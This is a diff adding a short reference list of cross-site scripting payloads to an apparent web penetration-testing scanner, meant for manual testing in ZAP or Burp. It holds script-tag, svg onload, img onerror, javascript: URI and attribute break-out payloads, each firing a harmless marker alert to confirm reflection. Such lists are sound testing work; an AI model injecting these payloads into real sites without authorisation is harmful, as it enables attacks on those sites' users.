@@ -1,0 +1,20 @@
+# Cross-Site Scripting payloads — reference list.
+# The scanner generates marker-tagged variants of these at runtime (see
+# src/webpentest/modules/xss.py). Use this list for manual testing in ZAP/Burp.
+# Replace MARKER with a unique string so you can confirm reflection.
+
+# --- element context ---
+<script>alert('MARKER')</script>
+
+# --- attribute break-out ---
+"><svg onload=alert('MARKER')>
+'><img src=x onerror=alert('MARKER')>
+
+# --- img onerror (no script tag needed) ---
+<img src=x onerror=alert('MARKER')>
+
+# --- javascript: URI (for href/src sinks) ---
+javascript:alert('MARKER')
+
+# --- event handler injection ---
+" onmouseover="alert('MARKER')
